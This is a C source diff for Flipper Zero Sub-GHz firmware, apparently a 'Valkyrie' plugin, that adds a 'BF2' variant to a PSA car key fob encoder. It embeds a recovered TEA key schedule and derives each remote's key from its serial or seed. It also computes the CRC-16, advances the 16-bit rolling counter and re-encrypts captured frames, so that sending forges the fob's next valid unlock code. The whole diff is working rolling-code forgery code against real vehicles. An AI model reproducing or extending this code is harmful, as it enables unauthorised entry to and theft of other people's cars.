@@ -27,6 +27,7 @@
 #define PSA_BF1_CONST_U4 0x0E0F5C41U
 #define PSA_BF1_CONST_U5 0x0F5C4123U
 #define PSA_BF1_START 0x23000000U
+#define PSA_BF2_START 0xF3000000U
 
 struct SubGhzProtocolEncoderPSA {
     SubGhzProtocolEncoderBase base;
@@ -46,6 +47,7 @@ struct SubGhzProtocolEncoderPSA {
     uint16_t crc;
     bool is_running;
     bool raw_replay;
+    bool is_bf2; /* type-0x36 BF2 variant: BF2 key (SCHED^seed) + 16-bit counter + button byte + CRC-16 */
 };
 
 static const SubGhzBlockConst subghz_protocol_psa_const = {
@@ -62,6 +64,25 @@ static const uint32_t PSA_BF1_KEY_SCHEDULE[4] = {
     0xE6B79A64U,
 };
 
+static const uint32_t PSA_BF2_KEY_SCHEDULE[4] = {
+    0x4039C240U,
+    0xEDA92CABU,
+    0x4306C02AU,
+    0x02192A04U,
+};
+
+/* CRC-16/BUYPASS (poly 0x8005, MSB-first, init 0) over the BF2 plaintext's first six
+ * bytes. Bitwise form (identical to the table in psa.c, host-verified) to avoid a 512-byte
+ * table in the plugin. */
+static uint16_t psa_crc16_bf2(const uint8_t* data, int len) {
+    uint16_t crc = 0;
+    for(int i = 0; i < len; i++) {
+        crc ^= (uint16_t)data[i] << 8;
+        for(int k = 0; k < 8; k++) crc = (crc & 0x8000) ? (uint16_t)((crc << 1) ^ 0x8005) : (uint16_t)(crc << 1);
+    }
+    return crc;
+}
+
 static uint8_t psa_btn_to_custom(uint8_t btn);
 static uint8_t psa_custom_to_btn(uint8_t custom_btn, uint8_t fallback_btn);
 static uint8_t psa_get_btn_code(void);
@@ -77,6 +98,7 @@ static uint8_t psa_calculate_tea_crc(uint32_t v0, uint32_t v1);
 static void psa_unpack_tea_result_to_buffer(uint8_t* buffer, uint32_t v0, uint32_t v1);
 static void psa_build_buffer_mode23(SubGhzProtocolEncoderPSA* instance, uint8_t* buffer, uint8_t* preserve_buffer01);
 static void psa_build_buffer_mode36(SubGhzProtocolEncoderPSA* instance, uint8_t* buffer, uint8_t* preserve_buffer01);
+static void psa_build_buffer_mode36_bf2(SubGhzProtocolEncoderPSA* instance, uint8_t* buffer, uint8_t* preserve_buffer01);
 static void psa_encoder_build_upload(SubGhzProtocolEncoderPSA* instance);
 
 static uint8_t psa_btn_to_custom(uint8_t btn) {
@@ -337,6 +359,47 @@ static void psa_build_buffer_mode36(SubGhzProtocolEncoderPSA* instance, uint8_t*
     }
 }
 
+/* BF2 type-0x36 frame (KAT build_buffer_bf2): BF2 key = SCHED ^ (0xF3000000|serial),
+ * plaintext v0 = serial<<8 | counter>>8, v1 = (counter&0xFF)<<24 | button<<16 | crc16,
+ * crc16 over [serial(3), counter(2), button(1)]. A 16-bit counter and a whole button byte.
+ * Building a BF2 remote's next frame with the BF1 layout/key yields a frame the car rejects. */
+static void psa_build_buffer_mode36_bf2(SubGhzProtocolEncoderPSA* instance, uint8_t* buffer, uint8_t* preserve_buffer01) {
+    memset(buffer, 0, 48);
+
+    uint32_t serial = instance->serial & 0xFFFFFF;
+    uint32_t counter = instance->counter & 0xFFFF;
+    uint8_t button = instance->button;
+
+    uint8_t crc_in[6] = {
+        (uint8_t)((serial >> 16) & 0xFF), (uint8_t)((serial >> 8) & 0xFF), (uint8_t)(serial & 0xFF),
+        (uint8_t)((counter >> 8) & 0xFF), (uint8_t)(counter & 0xFF), button};
+    uint16_t crc16 = psa_crc16_bf2(crc_in, 6);
+
+    uint32_t v0 = (serial << 8) | ((counter >> 8) & 0xFF);
+    uint32_t v1 = ((counter & 0xFF) << 24) | ((uint32_t)button << 16) | crc16;
+
+    /* BF2 key: use the recovered seed when it is the BF2 window (top byte 0xF3) and its
+     * low 24 bits are the serial; else the canonical 0xF3000000|serial. */
+    uint32_t bf_seed = PSA_BF2_START | serial;
+    if((instance->seed & 0xFFFFFF) == serial && (instance->seed >> 24) == 0xF3) {
+        bf_seed = instance->seed;
+    }
+    uint32_t working_key[4] = {
+        PSA_BF2_KEY_SCHEDULE[0] ^ bf_seed, PSA_BF2_KEY_SCHEDULE[1] ^ bf_seed,
+        PSA_BF2_KEY_SCHEDULE[2] ^ bf_seed, PSA_BF2_KEY_SCHEDULE[3] ^ bf_seed};
+
+    psa_tea_encrypt(&v0, &v1, working_key);
+    psa_unpack_tea_result_to_buffer(buffer, v0, v1);
+
+    if(preserve_buffer01 != NULL) {
+        buffer[0] = preserve_buffer01[0];
+        buffer[1] = preserve_buffer01[1];
+    } else {
+        buffer[0] = buffer[2] ^ buffer[6];
+        buffer[1] = buffer[3] ^ buffer[7];
+    }
+}
+
 static void psa_encoder_build_upload(SubGhzProtocolEncoderPSA* instance) {
     furi_assert(instance);
 
@@ -365,7 +428,11 @@ static void psa_encoder_build_upload(SubGhzProtocolEncoderPSA* instance) {
         if(instance->mode == 0x23) {
             psa_build_buffer_mode23(instance, buffer, preserve_ptr);
         } else if(instance->mode == 0x36) {
-            psa_build_buffer_mode36(instance, buffer, preserve_ptr);
+            if(instance->is_bf2) {
+                psa_build_buffer_mode36_bf2(instance, buffer, preserve_ptr);
+            } else {
+                psa_build_buffer_mode36(instance, buffer, preserve_ptr);
+            }
         } else {
             return;
         }
@@ -515,6 +582,7 @@ SubGhzProtocolStatus subghz_protocol_encoder_psa_deserialize(void* context, Flip
         uint8_t type = 0;
         uint16_t crc = 0;
         uint32_t seed = 0;
+        uint8_t bf_flag = 0; /* from the "Bf" field: 2 = BF2 */
 
         bool has_decrypted_data = true;
 
@@ -621,6 +689,19 @@ SubGhzProtocolStatus subghz_protocol_encoder_psa_deserialize(void* context, Flip
             }
         }
 
+        flipper_format_rewind(flipper_format);
+        if(flipper_format_read_string(flipper_format, "Bf", temp_str)) {
+            const char* bf_s = furi_string_get_cstr(temp_str);
+            for(size_t i = 0; i < strlen(bf_s); i++) {
+                char c = bf_s[i];
+                if(c == ' ') continue;
+                uint8_t nibble = (c >= '0' && c <= '9') ? c - '0' :
+                               (c >= 'A' && c <= 'F') ? c - 'A' + 10 :
+                               (c >= 'a' && c <= 'f') ? c - 'a' + 10 : 0;
+                bf_flag = (uint8_t)((bf_flag << 4) | nibble);
+            }
+        }
+
         /* Valkyrie 2026-11-10: if the capture carries no decrypted fields but Valkyrie
          * knows this remote's seed, decrypt it now so Send ROLLS the counter
          * (re-encrypts +1) instead of raw-replaying the same frame forever
@@ -669,6 +750,12 @@ SubGhzProtocolStatus subghz_protocol_encoder_psa_deserialize(void* context, Flip
             instance->crc = crc;
             instance->seed = seed; /* keep the full 32-bit seed, not just the low byte */
 
+            /* BF2 variant: explicit "Bf: 02" marker, or inferred from a BF2-window seed
+             * (top byte 0xF3 with the serial in its low 24 bits). */
+            instance->is_bf2 = (type == 0x36) &&
+                               (bf_flag == 2 ||
+                                ((seed >> 24) == 0xF3 && (seed & 0xFFFFFF) == (serial & 0xFFFFFF)));
+
             instance->mode = instance->type;
             if(instance->mode == 0x23 || instance->mode == 0) {
                 instance->mode = 0x23;
@@ -694,6 +781,8 @@ SubGhzProtocolStatus subghz_protocol_encoder_psa_deserialize(void* context, Flip
                 uint32_t mult = furi_hal_subghz_get_rolling_counter_mult();
                 instance->counter = (instance->counter + mult) & 0xFFFFFFFF;
             }
+            /* BF2 counter is 16-bit: wrap there so the re-encrypt and CRC-16 match the fob. */
+            if(instance->is_bf2) instance->counter &= 0xFFFF;
             FURI_LOG_I(
                 "PSA_ENC",
                 "roll cnt=%08lX override=%d mult=%ld mode=%02X",
@@ -712,7 +801,8 @@ SubGhzProtocolStatus subghz_protocol_encoder_psa_deserialize(void* context, Flip
             flipper_format_rewind(flipper_format);
 
             char cnt_str[24];
-            if(instance->type == 0x23) {
+            if(instance->type == 0x23 || instance->is_bf2) {
+                /* type 0x23 and BF2 both use a 16-bit counter field. */
                 snprintf(cnt_str, sizeof(cnt_str), "%02X %02X",
                         (unsigned int)((instance->counter >> 8) & 0xFF),
                         (unsigned int)(instance->counter & 0xFF));
